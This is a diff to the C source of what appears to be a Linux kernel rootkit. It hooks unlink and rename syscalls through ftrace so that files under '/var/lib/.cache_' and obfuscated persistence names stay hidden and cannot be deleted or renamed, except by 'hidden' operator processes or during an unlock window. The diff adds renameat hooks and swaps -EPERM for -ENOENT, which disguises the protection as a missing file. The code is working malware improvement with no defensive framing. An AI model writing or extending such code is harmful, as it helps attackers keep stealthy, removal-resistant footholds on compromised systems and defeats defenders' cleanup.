@@ -68,7 +68,7 @@ notrace noinline bool nch_canon_path(int dfd, const char __user *upath,
 }
 
 /* Decision on one path string (raw or canonical). */
-static notrace bool hide_path_str(const char *buf)
+static notrace bool hide_path_str(const char *buf, bool unlocked)
 {
     bool ret = false;
     int i, pid;
@@ -85,7 +85,7 @@ static notrace bool hide_path_str(const char *buf)
      * Now: only processes in hidden_pids (operator tools running as hidden)
      * get the exemption; all others see the path as hidden. */
     if (strstr(buf, "/var/lib/.cache_") != NULL) {
-        if (nch_unlock_active() ||
+        if (unlocked ||
             is_hidden_pid(current->pid) || is_hidden_pid(current->tgid))
             return ret; /* operator window / hidden tooling — allow */
         ret = true;  /* everyone else — hide */
@@ -101,7 +101,7 @@ static notrace bool hide_path_str(const char *buf)
     {
         const char *bname = strrchr(buf, '/');
         const char *name  = bname ? bname + 1 : buf;
-        if (!nch_unlock_active() &&
+        if (!unlocked &&
             (strcmp(name, nch_paf_3()) == 0 ||
              strcmp(name, nch_paf_4()) == 0 ||
              strncmp(name, nch_paf_6(), 12) == 0 ||
@@ -120,7 +120,7 @@ static notrace bool hide_path_str(const char *buf)
      * above keep stager/uninstall paths stat-able for internal tooling. */
     {
         const char *bname = strrchr(buf, '/');
-        if (!nch_unlock_active() && bname && bname[1] == '.' &&
+        if (!unlocked && bname && bname[1] == '.' &&
             strncmp(bname + 2, "cache_", 6) == 0) {
             ret = true;
             return ret;
@@ -128,7 +128,7 @@ static notrace bool hide_path_str(const char *buf)
     }
 
     /* Unlock token exposes pattern hits for operator cleanup/upgrade. */
-    if (!nch_unlock_active()) {
+    if (!unlocked) {
         for (i = 0; nch_patterns[i] != NULL; i++) {
             if (basename_contains_pattern(buf, nch_patterns[i])) {
                 ret = true;
@@ -187,12 +187,14 @@ bool should_hide_path_at(int dfd, const char __user *pathname)
     /* Evaluate BOTH the raw name and the canonical target and OR them:
      * a symlink whose name matches a hidden pattern must stay hidden, and
      * //, /./, /../ or symlinks that resolve INTO a hidden path must hide. */
-    ret = hide_path_str(buf);
+    bool unlocked = nch_unlock_active();
+
+    ret = hide_path_str(buf, unlocked);
     if (!ret) {
         canon = __getname();
         if (canon) {
             if (nch_canon_path(dfd, pathname, canon, PATH_MAX))
-                ret = hide_path_str(canon);
+                ret = hide_path_str(canon, unlocked);
             __putname(canon);
         }
     }
@@ -232,6 +234,8 @@ static notrace bool should_hide_path_kern(const char *kpath)
     if (strstr(kpath, "/var/lib/.cache_") != NULL) {
         if (is_hidden_pid(current->pid) || is_hidden_pid(current->tgid))
             return false; /* hidden operator — allow */
+        if (nch_unlock_cached_state())
+            return false; /* unlock window — allow (cached: atomic ctx) */
         return true;     /* everyone else — hide */
     }
     /* v8.10: mirror should_hide_path() explicit persistence name checks.
@@ -848,7 +852,7 @@ static void nch_unlock_work_fn(struct work_struct *w)
 
 static DECLARE_DELAYED_WORK(nch_unlock_work, nch_unlock_work_fn);
 
-static notrace bool unlink_str_protected(const char *buf)
+static notrace bool unlink_str_protected(const char *buf, bool unlocked)
 {
     bool ret = false;
 
@@ -911,12 +915,14 @@ notrace noinline bool unlink_path_is_protected_at(int dfd, const char __user *up
 
     /* Raw OR canonical: relative paths, //, /./, /../ and symlink aliases
      * must all hit the same protection. */
-    ret = unlink_str_protected(buf);
+    bool unlocked = nch_unlock_active();
+
+    ret = unlink_str_protected(buf, unlocked);
     if (!ret) {
         canon = __getname();
         if (canon) {
             if (nch_canon_path(dfd, upath, canon, PATH_MAX))
-                ret = unlink_str_protected(canon);
+                ret = unlink_str_protected(canon, unlocked);
             __putname(canon);
         }
     }
@@ -943,8 +949,8 @@ static notrace asmlinkage long hooked_sys_unlink(const struct pt_regs *regs)
 {
     const char __user *upath = (const char __user *)regs->di;
 
-    if (unlink_path_is_protected(upath))
-        return -EPERM;
+    if (!is_hidden_pid(current->pid) && unlink_path_is_protected(upath))
+        return -ENOENT;
     return real_sys_unlink(regs);
 }
 
@@ -959,9 +965,41 @@ static notrace asmlinkage long hooked_sys_rename(const struct pt_regs *regs)
     const char __user *oldp = (const char __user *)regs->di;
     const char __user *newp = (const char __user *)regs->si;
 
-    if (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp))
-        return -EPERM;
+    if (!is_hidden_pid(current->pid) &&
+        (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp)))
+        return -ENOENT;
     return real_sys_rename(regs);
+}
+
+static asmlinkage long (*real_sys_renameat)(const struct pt_regs *);
+static asmlinkage long (*real_sys_renameat32)(const struct pt_regs *);
+
+static notrace asmlinkage long hooked_sys_renameat(const struct pt_regs *regs)
+{
+    int olddfd = (int)regs->di;
+    const char __user *oldp = (const char __user *)regs->si;
+    int newdfd = (int)regs->dx;
+    const char __user *newp = (const char __user *)regs->r10;
+
+    if (!is_hidden_pid(current->pid) &&
+        (unlink_path_is_protected_at(olddfd, oldp) ||
+         unlink_path_is_protected_at(newdfd, newp)))
+        return -ENOENT;
+    return real_sys_renameat(regs);
+}
+
+static notrace asmlinkage long hooked_sys_renameat32(const struct pt_regs *regs)
+{
+    int olddfd = (int)regs->bx;
+    const char __user *oldp = (const char __user *)regs->cx;
+    int newdfd = (int)regs->dx;
+    const char __user *newp = (const char __user *)regs->si;
+
+    if (!is_hidden_pid(current->pid) &&
+        (unlink_path_is_protected_at(olddfd, oldp) ||
+         unlink_path_is_protected_at(newdfd, newp)))
+        return -ENOENT;
+    return real_sys_renameat32(regs);
 }
 
 static notrace asmlinkage long hooked_sys_renameat2(const struct pt_regs *regs)
@@ -971,8 +1009,9 @@ static notrace asmlinkage long hooked_sys_renameat2(const struct pt_regs *regs)
     int newdfd = (int)regs->dx;
     const char __user *newp = (const char __user *)regs->r10;
 
-    if (unlink_path_is_protected_at(olddfd, oldp) ||
-        unlink_path_is_protected_at(newdfd, newp))
+    if (!is_hidden_pid(current->pid) &&
+        (unlink_path_is_protected_at(olddfd, oldp) ||
+         unlink_path_is_protected_at(newdfd, newp)))
         return -ENOENT;
     return real_sys_renameat2(regs);
 }
@@ -994,8 +1033,8 @@ static notrace asmlinkage long hooked_sys_unlink32(const struct pt_regs *regs)
 {
     const char __user *upath = (const char __user *)regs->bx;
 
-    if (unlink_path_is_protected(upath))
-        return -EPERM;
+    if (!is_hidden_pid(current->pid) && unlink_path_is_protected(upath))
+        return -ENOENT;
     return real_sys_unlink32(regs);
 }
 
@@ -1004,8 +1043,9 @@ static notrace asmlinkage long hooked_sys_rename32(const struct pt_regs *regs)
     const char __user *oldp = (const char __user *)regs->bx;
     const char __user *newp = (const char __user *)regs->cx;
 
-    if (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp))
-        return -EPERM;
+    if (!is_hidden_pid(current->pid) &&
+        (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp)))
+        return -ENOENT;
     return real_sys_rename32(regs);
 }
 
@@ -1041,6 +1081,8 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_getpriority", hooked_sys_getpriority, &real_sys_getpriority32),
     HOOK("__x64_sys_unlinkat",  hooked_sys_unlinkat, &real_sys_unlinkat),
     HOOK("__x64_sys_rename",    hooked_sys_rename,   &real_sys_rename),
+    HOOK("__x64_sys_renameat",  hooked_sys_renameat,  &real_sys_renameat),
+    HOOK("__ia32_sys_renameat", hooked_sys_renameat32, &real_sys_renameat32),
     HOOK("__x64_sys_renameat2", hooked_sys_renameat2, &real_sys_renameat2),
     HOOK("__x64_sys_unlink",    hooked_sys_unlink,   &real_sys_unlink),
     HOOK("__ia32_sys_unlinkat",  hooked_sys_unlinkat32, &real_sys_unlinkat32),
